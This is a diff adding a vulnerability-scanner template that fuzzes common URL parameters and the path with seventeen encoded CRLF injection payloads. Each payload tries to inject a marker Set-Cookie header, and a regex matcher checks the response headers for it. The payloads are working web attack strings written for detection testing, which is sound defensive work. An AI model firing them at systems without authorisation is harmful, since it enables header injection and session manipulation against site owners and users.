@@ -1,0 +1,51 @@
+id: jaeles-crlf-injection-fuzz
+name: CRLF Injection
+author: Gocha Okradze
+severity: high
+tags:
+- common
+- crlf
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  - /{{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - '%%0a0aSet-Cookie:crlf=injection'
+    - '%0aSet-Cookie:crlf=injection'
+    - '%0d%0aSet-Cookie:crlf=injection'
+    - '%0dSet-Cookie:crlf=injection'
+    - '%23%0aSet-Cookie:crlf=injection'
+    - '%23%0d%0aSet-Cookie:crlf=injection'
+    - '%23%0dSet-Cookie:crlf=injection'
+    - '%25%30%61Set-Cookie:crlf=injection'
+    - '%25%30aSet-Cookie:crlf=injection'
+    - '%250aSet-Cookie:crlf=injection'
+    - '%25250aSet-Cookie:crlf=injection'
+    - '%2e%2e%2f%0d%0aSet-Cookie:crlf=injection'
+    - '%2f%2e%2e%0d%0aSet-Cookie:crlf=injection'
+    - '%2F..%0d%0aSet-Cookie:crlf=injection'
+    - '%3f%0d%0aSet-Cookie:crlf=injection'
+    - '%3f%0dSet-Cookie:crlf=injection'
+    - '%u000aSet-Cookie:crlf=injection'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: header
+    regex:
+    - '(?im-s:^Set-Cookie: crlf=injection)'
